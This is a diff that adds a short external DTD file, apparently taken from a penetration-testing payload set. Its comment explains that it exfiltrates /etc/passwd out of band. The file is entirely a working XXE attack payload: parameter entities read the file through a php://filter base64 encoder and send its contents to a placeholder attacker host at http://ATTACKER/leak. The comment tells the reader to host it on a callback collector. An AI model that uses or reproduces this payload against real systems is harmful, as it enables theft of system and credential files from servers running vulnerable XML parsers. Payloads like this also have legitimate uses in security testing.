@@ -1,0 +1,6 @@
+<!-- OOB exfiltration of /etc/passwd via base64 (newline-safe) to your callback.
+     Host this file on your collector / interactsh, replace ATTACKER accordingly. -->
+<!ENTITY % file SYSTEM "php://filter/read=convert.base64-encode/resource=/etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://ATTACKER/leak?d=%file;'>">
+%eval;
+%exfil;
